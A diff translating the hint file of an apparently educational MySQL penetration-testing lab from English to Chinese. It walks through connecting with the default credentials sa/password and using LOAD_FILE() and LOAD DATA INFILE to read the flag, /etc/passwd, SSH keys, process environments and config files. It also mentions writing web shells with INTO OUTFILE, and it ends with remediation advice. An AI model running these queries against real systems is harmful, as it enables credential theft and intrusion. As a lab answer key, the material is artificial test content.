@@ -24,15 +24,11 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding File System Access Through Databases
+      ## 理解通过数据库的文件系统访问
 
-      This lab is the culmination of the database penetration testing
-      series. You have progressed from **detection** through
-      **authentication** and **query execution** to now demonstrating
-      **file system access** -- one of the most impactful findings in
-      a database security assessment.
+      本靶场是数据库渗透测试系列的收官。你已从**检测**，经过**身份认证**与**查询执行**，推进到如今演示**文件系统访问**——这是数据库安全评估中最具影响力的发现之一。
 
-      ### The Attack Chain So Far
+      ### 迄今为止的攻击链
 
       ```
       1. Service Detection    -> Found MySQL on port 3306
@@ -44,60 +40,55 @@ hints:
       7. File System Access   -> Full filesystem exploration (this lab)
       ```
 
-      ### Why File System Access is Critical
+      ### 为何文件系统访问至关重要
 
-      When an attacker gains filesystem access through a database:
+      当攻击者通过数据库获得文件系统访问权限时：
 
-      - **Sensitive configuration files** can be read, revealing
-        credentials for other services
-      - **Application source code** can be exfiltrated, exposing
-        business logic and additional vulnerabilities
-      - **System files** reveal OS details, user accounts, and
-        network configuration
-      - **Log files** may contain session tokens, passwords, or
-        other sensitive information
-      - **SSH keys** and certificates can enable lateral movement
+      - **敏感的配置文件**可被读取，泄露其他服务的凭据
+      - **应用源代码**可被外传，暴露业务逻辑与更多漏洞
+      - **系统文件**揭示操作系统细节、用户账户与网络配置
+      - **日志文件**可能包含会话令牌、密码或其他敏感信息
+      - **SSH 密钥**与证书可助横向移动
 
-      ### Methods for Filesystem Access in MySQL
+      ### MySQL 中获取文件系统访问的方法
 
-      | Method              | Direction | Privilege Required |
+      | 方法              | 方向 | 所需权限 |
       |---------------------|-----------|-------------------|
-      | `LOAD_FILE()`       | Read      | FILE              |
-      | `INTO OUTFILE`      | Write     | FILE              |
-      | `INTO DUMPFILE`     | Write     | FILE              |
-      | `LOAD DATA INFILE`  | Read      | FILE              |
-      | `system` (client)   | Execute   | Local client only |
+      | `LOAD_FILE()`       | 读      | FILE              |
+      | `INTO OUTFILE`      | 写     | FILE              |
+      | `INTO DUMPFILE`     | 写     | FILE              |
+      | `LOAD DATA INFILE`  | 读      | FILE              |
+      | `system`（客户端）   | 执行   | 仅本地客户端 |
 
-      In this lab, you will use multiple techniques to read the flag
-      file and demonstrate comprehensive filesystem access.
+      本靶场中，你将使用多种技术读取 Flag 文件，并演示全面的文件系统访问。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## MySQL File System Access Tools and Techniques
+      ## MySQL 文件系统访问工具与技术
 
-      ### Method 1: LOAD_FILE() Function
+      ### 方法 1：LOAD_FILE() 函数
 
-      The primary method for reading files through MySQL:
+      通过 MySQL 读取文件的主要方法：
 
       ```sql
       SELECT LOAD_FILE('/path/to/file');
       ```
 
-      **Advantages:**
-      - Simple, single-statement file reading
-      - Works with any SELECT-capable connection
-      - Returns file contents as a string
+      **优点：**
+      - 单条语句即可读取文件，简单直接
+      - 适用于任何可执行 SELECT 的连接
+      - 以字符串返回文件内容
 
-      **Limitations:**
-      - Read-only (cannot execute commands)
-      - Subject to `secure_file_priv` restrictions
-      - File must be readable by the MySQL process
-      - File size limited by `max_allowed_packet`
+      **缺点：**
+      - 只读（无法执行命令）
+      - 受 `secure_file_priv` 限制
+      - 文件必须可被 MySQL 进程读取
+      - 文件大小受 `max_allowed_packet` 限制
 
-      ### Method 2: LOAD DATA INFILE
+      ### 方法 2：LOAD DATA INFILE
 
-      An alternative way to read file contents into a table:
+      将文件内容读入表的另一种方式：
 
       ```sql
       -- Create a temporary table to hold the file contents
@@ -113,10 +104,9 @@ hints:
       DROP TEMPORARY TABLE tmp_file;
       ```
 
-      ### Method 3: MySQL Client system Command
+      ### 方法 3：MySQL 客户端的 system 命令
 
-      If you are using the interactive MySQL client, you can execute
-      local system commands (these run on YOUR machine, not the server):
+      如果你使用交互式 MySQL 客户端，可以执行本地系统命令（这些命令在你的机器上运行，而不是服务器上）：
 
       ```sql
       -- This runs on the CLIENT machine, not the server
@@ -124,31 +114,28 @@ hints:
       system cat /etc/hostname
       ```
 
-      **Important:** The `system` command executes on the client side.
-      It does not run commands on the database server.
+      **重要：** `system` 命令在客户端执行，不会在数据库服务器上运行命令。
 
-      ### Method 4: INTO OUTFILE (Writing Files)
+      ### 方法 4：INTO OUTFILE（写入文件）
 
-      You can write data to the server filesystem:
+      你可以向服务器文件系统写入数据：
 
       ```sql
       SELECT 'file content here' INTO OUTFILE '/tmp/output.txt';
       ```
 
-      This is useful for writing web shells or backdoors but is not
-      needed for reading the flag in this lab.
+      这对写入 Web shell 或后门很有用，但本靶场读取 Flag 不需要。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Advanced Filesystem Exploration Through MySQL
+      ## 通过 MySQL 进行高级文件系统探查
 
-      ### Systematic File Exploration
+      ### 系统化文件探查
 
-      When you have `LOAD_FILE()` access, perform systematic exploration
-      to map the target system:
+      当你拥有 `LOAD_FILE()` 访问权限时，进行系统化探查以绘制目标系统：
 
-      #### Operating System Information
+      #### 操作系统信息
 
       ```sql
       -- Identify the OS
@@ -164,7 +151,7 @@ hints:
       SELECT LOAD_FILE('/proc/net/if_inet6');
       ```
 
-      #### User and Authentication Files
+      #### 用户与认证文件
 
       ```sql
       -- List system users
@@ -180,7 +167,7 @@ hints:
       SELECT LOAD_FILE('/root/.ssh/authorized_keys');
       ```
 
-      #### Application and Service Configuration
+      #### 应用与服务配置
 
       ```sql
       -- MySQL configuration
@@ -196,7 +183,7 @@ hints:
       SELECT LOAD_FILE('/var/www/html/config.php');
       ```
 
-      #### Process and System Information
+      #### 进程与系统信息
 
       ```sql
       -- Running processes (Linux /proc filesystem)
@@ -207,51 +194,50 @@ hints:
       SELECT LOAD_FILE('/proc/self/environ');
       ```
 
-      ### Key Files for This Lab
+      ### 本靶场的关键文件
 
-      The flag for this lab is located at `/tmp/flag.txt`. Use
-      `LOAD_FILE()` to read it directly.
+      本靶场的 Flag 位于 `/tmp/flag.txt`。使用 `LOAD_FILE()` 直接读取它。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Workflow for This Lab
+      ## 本靶场的分步工作流程
 
-      ### Step 1: Install the MySQL Client
+      ### 第 1 步：安装 MySQL 客户端
 
       ```bash
       sudo apt install -y default-mysql-client
       ```
 
-      ### Step 2: Connect to the Database
+      ### 第 2 步：连接数据库
 
-      Use the known credentials (`sa` / `password`):
+      使用已知凭据（`sa` / `password`）：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target>
       ```
 
-      ### Step 3: Verify FILE Privilege
+      ### 第 3 步：核实 FILE 权限
 
-      Confirm you have the necessary privilege:
+      确认你拥有所需的权限：
 
       ```sql
       SHOW GRANTS;
       ```
 
-      Look for `ALL PRIVILEGES` or `FILE` in the output.
+      在输出中查找 `ALL PRIVILEGES` 或 `FILE`。
 
-      ### Step 4: Check Security Restrictions
+      ### 第 4 步：检查安全限制
 
       ```sql
       SHOW VARIABLES LIKE 'secure_file_priv';
       ```
 
-      An empty value means unrestricted file access.
+      空值表示文件访问不受限制。
 
-      ### Step 5: Demonstrate Filesystem Access
+      ### 第 5 步：演示文件系统访问
 
-      Start with reconnaissance files to prove filesystem access:
+      先用侦察文件证明文件系统访问：
 
       ```sql
       -- Read system hostname
@@ -264,15 +250,15 @@ hints:
       SELECT LOAD_FILE('/etc/os-release');
       ```
 
-      ### Step 6: Read the Flag File
+      ### 第 6 步：读取 Flag 文件
 
       ```sql
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      ### Step 7: Explore Further (Optional)
+      ### 第 7 步：进一步探查（可选）
 
-      Demonstrate the full scope of access for your report:
+      为你的报告演示访问的完整范围：
 
       ```sql
       -- MySQL configuration
@@ -285,37 +271,36 @@ hints:
       SELECT LOAD_FILE('/etc/hosts');
       ```
 
-      ### Step 8: Document All Findings
+      ### 第 8 步：记录所有发现
 
-      For a thorough penetration test report, document:
-      - All files you were able to read
-      - Any sensitive information discovered
-      - The attack chain from detection to filesystem access
-      - Remediation recommendations
+      为一份详尽的渗透测试报告，记录：
+      - 你能够读取的所有文件
+      - 发现的任何敏感信息
+      - 从检测到文件系统访问的攻击链
+      - 修复建议
 
-      ### Step 9: Submit the Flag
+      ### 第 9 步：提交 Flag
 
-      Copy the flag from the `LOAD_FILE('/tmp/flag.txt')` output
-      and submit it to complete the lab.
+      从 `LOAD_FILE('/tmp/flag.txt')` 的输出中复制 Flag 并提交，完成本靶场。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands for This Lab
+      ## 本靶场的精确命令
 
-      ### Connect and Read the Flag
+      ### 连接并读取 Flag
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      ### Interactive Session Approach
+      ### 交互式会话方式
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target>
       ```
 
-      Then at the MySQL prompt:
+      然后在 MySQL 提示符下执行：
 
       ```sql
       SHOW GRANTS;
@@ -323,9 +308,9 @@ hints:
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      ### Full Reconnaissance Script
+      ### 完整侦察脚本
 
-      Run all of these for a comprehensive filesystem assessment:
+      运行以下全部命令，进行全面的文件系统评估：
 
       ```bash
       # Read the flag
@@ -343,9 +328,9 @@ hints:
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target> -e "SELECT LOAD_FILE('/etc/hosts');"
       ```
 
-      ### Alternative: LOAD DATA INFILE
+      ### 替代方案：LOAD DATA INFILE
 
-      If `LOAD_FILE()` does not work, try this alternative:
+      如果 `LOAD_FILE()` 不生效，试试这个替代方案：
 
       ```sql
       CREATE TEMPORARY TABLE flag_data (line TEXT);
@@ -354,30 +339,30 @@ hints:
       DROP TEMPORARY TABLE flag_data;
       ```
 
-      ### Troubleshooting
+      ### 故障排查
 
-      If `LOAD_FILE()` returns NULL:
-      - Check privileges: `SHOW GRANTS;`
-      - Check restrictions: `SHOW VARIABLES LIKE 'secure_file_priv';`
-      - Verify the file path is correct
-      - Try reading a known file first: `SELECT LOAD_FILE('/etc/hostname');`
+      如果 `LOAD_FILE()` 返回 NULL：
+      - 检查权限：`SHOW GRANTS;`
+      - 检查限制：`SHOW VARIABLES LIKE 'secure_file_priv';`
+      - 核实文件路径是否正确
+      - 先尝试读取一个已知文件：`SELECT LOAD_FILE('/etc/hostname');`
 
-      If you cannot connect:
-      - Verify credentials: `sa` / `password`
-      - Check port: `nmap -p 3306 <target>`
+      如果无法连接：
+      - 核实凭据：`sa` / `password`
+      - 检查端口：`nmap -p 3306 <target>`
 
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整解法演练
 
-      ### Step 1: Connect to the Database
+      ### 第 1 步：连接数据库
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       Welcome to the MariaDB monitor.
       Your MySQL connection id is 7
@@ -386,13 +371,13 @@ hints:
       MariaDB [(none)]>
       ```
 
-      ### Step 2: Verify Privileges
+      ### 第 2 步：核实权限
 
       ```sql
       SHOW GRANTS;
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +-------------------------------------------+
       | Grants for sa@%                           |
@@ -401,13 +386,13 @@ hints:
       +-------------------------------------------+
       ```
 
-      ### Step 3: Check File Access Restrictions
+      ### 第 3 步：检查文件访问限制
 
       ```sql
       SHOW VARIABLES LIKE 'secure_file_priv';
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +------------------+-------+
       | Variable_name    | Value |
@@ -416,13 +401,13 @@ hints:
       +------------------+-------+
       ```
 
-      ### Step 4: Read System Files for Reconnaissance
+      ### 第 4 步：读取系统文件进行侦察
 
       ```sql
       SELECT LOAD_FILE('/etc/passwd');
       ```
 
-      **Expected Output (partial):**
+      **预期输出（部分）：**
       ```
       root:x:0:0:root:/root:/bin/bash
       daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
@@ -430,13 +415,13 @@ hints:
       mysql:x:999:999::/home/mysql:/bin/sh
       ```
 
-      ### Step 5: Read the Flag
+      ### 第 5 步：读取 Flag
 
       ```sql
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +------------------------------+
       | LOAD_FILE('/tmp/flag.txt')    |
@@ -445,22 +430,22 @@ hints:
       +------------------------------+
       ```
 
-      ### One-Line Solution
+      ### 单行解法
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - `LOAD_FILE()` provides filesystem read access through MySQL
-      - The `FILE` privilege (part of `ALL PRIVILEGES`) enables this
-      - `secure_file_priv` can restrict access but is often unconfigured
-      - Database compromise can escalate to full filesystem enumeration
-      - This completes the database attack chain: detection -> auth ->
-        query -> file system access
+      - `LOAD_FILE()` 通过 MySQL 提供文件系统读取访问
+      - `FILE` 权限（属于 `ALL PRIVILEGES`）使这成为可能
+      - `secure_file_priv` 可限制访问，但往往未配置
+      - 数据库失陷可升级为完整的文件系统枚举
+      - 这完成了数据库攻击链：检测 -> 认证 ->
+        查询 -> 文件系统访问
 
-      ### Full Attack Chain Summary
+      ### 完整攻击链汇总
 
       ```
       Lab 6-1: nmap -sV -p 3306 <target>           -> Service detected
@@ -472,19 +457,18 @@ hints:
       Lab 6-7: SELECT LOAD_FILE('/etc/passwd');       -> Full FS access
       ```
 
-      ### Remediation Recommendations
+      ### 修复建议
 
-      - Revoke `FILE` privilege from all non-administrative accounts
-      - Set `secure_file_priv` to restrict file access
-      - Use `GRANT` with specific privileges instead of `ALL PRIVILEGES`
-      - Run MySQL with a dedicated low-privilege system user
-      - Implement network segmentation to limit database access
-      - Enable audit logging to detect `LOAD_FILE()` usage
-      - Enforce strong passwords and disable remote root access
-      - Use TLS/SSL for database connections
+      - 撤销所有非管理账户的 `FILE` 权限
+      - 设置 `secure_file_priv` 以限制文件访问
+      - 使用带具体权限的 `GRANT`，而不是 `ALL PRIVILEGES`
+      - 以专用的低权限系统用户运行 MySQL
+      - 实施网络分段以限制数据库访问
+      - 启用审计日志，以发现 `LOAD_FILE()` 的使用
+      - 强制使用强密码，并禁用远程 root 访问
+      - 数据库连接使用 TLS/SSL
 
-      Submit the flag value to complete this lab and the database
-      security assessment series.
+      提交 Flag 值，完成本靶场与数据库安全评估系列。
 
 credentials:
   - username: "sa"
